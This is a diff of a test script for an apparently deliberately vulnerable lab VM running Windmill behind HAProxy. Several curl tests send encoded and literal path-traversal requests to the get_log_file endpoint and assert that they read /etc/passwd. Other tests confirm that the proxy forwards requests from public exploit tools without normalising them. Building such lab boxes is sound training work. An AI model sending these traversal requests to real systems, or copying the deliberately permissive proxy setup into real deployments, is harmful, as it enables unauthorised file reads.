@@ -1,52 +1,55 @@
 #!/usr/bin/env bash
-# Windfall — off-VM tests. Needs root, nginx, openssh-server, curl, jq, python3.
-# Runs in a disposable container/VM; it starts nginx on 18080 and mocks on 18000/18001.
+# Off-VM tests. Needs root, haproxy, openssh-server, curl, jq, python3.
+# Runs in a disposable container/VM; it starts HAProxy on 18080 and mocks on 18000-18003.
 #
-# What this proves:   nginx forwarding of the encoded traversal, the Host redirect,
-#                     sshd drop-in precedence, seed-script control flow (incl. the
-#                     refusal to finish while the vendor default login works), and
-#                     that the self-heal script runs.
+# What this proves:   the HAProxy front end (vhost redirect, untouched path forwarding
+#                     at any traversal depth, incl. the public tools' depth 6), sshd
+#                     drop-in precedence, seed-script control flow (incl. the refusal to
+#                     finish while the vendor default login works), and that the
+#                     self-heal script runs.
 # What it cannot:     anything about the real Windmill binary, the kernel exploit,
 #                     or the built VM. Those are covered by build/verify.sh on the VM.
 
 set -uo pipefail
 cd "$(dirname "$0")/.." || exit 1
-W="$(mktemp -d)"; trap 'kill $(jobs -p) 2>/dev/null; nginx -p "$W" -c "$W/nginx.conf" -s stop 2>/dev/null; rm -rf "$W"' EXIT
+W="$(mktemp -d)"; trap 'kill $(jobs -p) 2>/dev/null; [[ -f "$W/hap.pid" ]] && kill "$(cat "$W/hap.pid")" 2>/dev/null; rm -rf "$W"' EXIT
 PASS=0; FAIL=0
 t() { local d="$1"; shift; if "$@" >/dev/null 2>&1; then echo "PASS  $d"; PASS=$((PASS+1)); else echo "FAIL  $d"; FAIL=$((FAIL+1)); fi; }
 
 . build/config.env
 
-# ── nginx ────────────────────────────────────────────────────────────────────
-mkdir -p /tmp/windmill/logs "$W/logs"
+# ── HAProxy front end ────────────────────────────────────────────────────────
+mkdir -p /tmp/windmill/logs
 python3 tests/mock_upstream.py 18000 2>"$W/upstream.log" &
-sed "s/__BOX_FQDN__/$BOX_FQDN/g; s/__WM_PORT__/18000/g; s/listen 80/listen 18080/g" \
-    build/nginx/windfall.conf > "$W/site.conf"
-cat > "$W/nginx.conf" <<NG
-pid $W/nginx.pid; error_log $W/logs/error.log;
-events {}
-http { access_log $W/logs/access.log; include $W/site.conf; }
-NG
-t "nginx -t accepts the shipped config" nginx -t -p "$W" -c "$W/nginx.conf"
-nginx -p "$W" -c "$W/nginx.conf"; sleep 1
+# Same file the box uses; only the bind port, chroot/user and log target differ.
+sed "s/__BOX_FQDN__/$BOX_FQDN/g; s/__WM_PORT__/18000/g; s/bind :80/bind 127.0.0.1:18080/; \
+     s#^    chroot .*##; s#^    user .*##; s#^    group .*##; s#^    daemon##; \
+     s#log /dev/log local0 warning#log stdout format raw local0 warning#" \
+    build/haproxy/haproxy.cfg > "$W/haproxy.cfg"
+t "haproxy -c accepts the shipped config" haproxy -c -q -f "$W/haproxy.cfg"
+haproxy -f "$W/haproxy.cfg" -D -p "$W/hap.pid"; sleep 1
 U="http://127.0.0.1:18080"; HH="Host: $BOX_FQDN"; LF="$U/api/w/default/jobs_u/get_log_file"
 t "IP access -> 301 to http://$BOX_FQDN/" bash -c "curl -s -D - -o /dev/null $U/ | grep -qi '^location: http://$BOX_FQDN/'"
 t "redirect keeps the request path"       bash -c "curl -s -D - -o /dev/null $U/api/version | grep -qi '^location: http://$BOX_FQDN/api/version'"
+t "lookalike Host (evil.$BOX_FQDN) is redirected, not proxied" \
+    bash -c "[[ \$(curl -s -o /dev/null -w '%{http_code}' -H 'Host: evil.$BOX_FQDN' $U/api/version) == 301 ]]"
 t "$BOX_FQDN is proxied"                  bash -c "curl -sf -H '$HH' $U/api/version | grep -q 1.603.0"
+t "$BOX_FQDN:8080 (port in Host) is proxied" bash -c "curl -sf -H 'Host: $BOX_FQDN:8080' $U/api/version | grep -q 1.603.0"
 t "encoded ..%2f traversal reaches upstream raw and reads /etc/passwd" \
     bash -c "curl -sf -H '$HH' '$LF/..%2f..%2f..%2f..%2fetc%2fpasswd' | grep -q '^root:'"
 t "upstream received the undecoded ..%2f" grep -q 'get_log_file/..%2f' "$W/upstream.log"
-# Observed nginx behaviour (documented in qa/QA-REPORT.md QA-05): a literal ../ that
-# stays inside the URL root is forwarded RAW via $request_uri; one that climbs above
-# it is rejected with 400. So encoding is NOT strictly required by the proxy.
-t "literal ../ x6+ (climbs above URL root) is rejected 400 by nginx" \
-    bash -c "[[ \$(curl -s --path-as-is -o /dev/null -w '%{http_code}' -H '$HH' '$LF/../../../../../../etc/passwd') == 400 ]]"
-t "ENCODED ..%2f x6 is ALSO rejected 400 (nginx decodes %2f before normalising)" \
-    bash -c "[[ \$(curl -s -o /dev/null -w '%{http_code}' -H '$HH' '$LF/..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd') == 400 ]]"
-t "literal ../ x3 is forwarded raw to upstream (encoding not required)" \
-    bash -c "curl -s --path-as-is -H '$HH' '$LF/../../../etc/passwd' >/dev/null; grep -q 'get_log_file/\.\./\.\./\.\./etc/passwd' '$W/upstream.log'"
-t "no 'Server: nginx/<version>' banner"   bash -c "! curl -s -D - -o /dev/null -H '$HH' $U/ | grep -qi '^server: nginx/'"
-t "websocket upgrade header forwarded only on request" \
+# QA-05: the public tools (windfall.py, Metasploit) hard-code depth 6 and encode with
+# quote(safe=""), i.e. ..%2F x6. nginx answered 400 to that; HAProxy must not.
+t "public-tool request (..%2F x6) is forwarded and reads /etc/passwd" \
+    bash -c "curl -sf -H '$HH' '$LF/..%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd' | grep -q '^root:'"
+t "deep traversal (..%2F x12) is forwarded too" \
+    bash -c "curl -sf -H '$HH' '$LF/$(printf '..%%2F%.0s' $(seq 12))etc%2Fpasswd' | grep -q '^root:'"
+t "literal ../ x6 is forwarded raw (no proxy normalisation)" \
+    bash -c "curl -s --path-as-is -H '$HH' '$LF/../../../../../../etc/passwd' >/dev/null; grep -q 'get_log_file/\.\./\.\./\.\./\.\./\.\./\.\./etc/passwd' '$W/upstream.log'"
+# The mock upstream sends its own "Server: BaseHTTP/..." header; HAProxy must not add
+# or replace it with anything identifying itself (it never does by default).
+t "proxy adds no identifying header"     bash -c "! curl -s -D - -o /dev/null -H '$HH' $U/api/version | grep -qiE '^(server|via|x-powered-by):.*haproxy'"
+t "websocket upgrade request is accepted" \
     bash -c "curl -s -o /dev/null -H '$HH' -H 'Upgrade: websocket' -H 'Connection: Upgrade' $U/api/version"
 
 # ── sshd drop-in precedence ──────────────────────────────────────────────────
@@ -54,11 +57,11 @@ if command -v sshd >/dev/null; then
     mkdir -p /run/sshd /etc/ssh/sshd_config.d; ssh-keygen -A >/dev/null 2>&1
     BK="$W/sshd.d.bak"; cp -a /etc/ssh/sshd_config.d "$BK"; rm -f /etc/ssh/sshd_config.d/*.conf
     echo 'PasswordAuthentication yes' > /etc/ssh/sshd_config.d/50-cloud-init.conf
-    printf 'PasswordAuthentication no\nPermitRootLogin no\n' > /etc/ssh/sshd_config.d/99-windfall.conf
+    printf 'PasswordAuthentication no\nPermitRootLogin no\n' > /etc/ssh/sshd_config.d/99-old.conf
     t "[regression demo] old 99- drop-in LOSES to 50-cloud-init" bash -c "sshd -T | grep -qx 'passwordauthentication yes'"
-    rm -f /etc/ssh/sshd_config.d/99-windfall.conf
-    sed -n '/^cat > \/etc\/ssh\/sshd_config.d\/00-windfall.conf/,/^EOF/p' build/03-harden.sh | sed '1d;$d' \
-        > /etc/ssh/sshd_config.d/00-windfall.conf
+    rm -f /etc/ssh/sshd_config.d/99-old.conf
+    sed -n '/^cat > \/etc\/ssh\/sshd_config.d\/00-hardening.conf/,/^EOF/p' build/03-harden.sh | sed '1d;$d' \
+        > /etc/ssh/sshd_config.d/00-hardening.conf
     t "new 00- drop-in wins even with 50-cloud-init present" bash -c "sshd -T | grep -qx 'passwordauthentication no' && sshd -T | grep -qx 'permitrootlogin no'"
     rm -rf /etc/ssh/sshd_config.d; mv "$BK" /etc/ssh/sshd_config.d
 fi
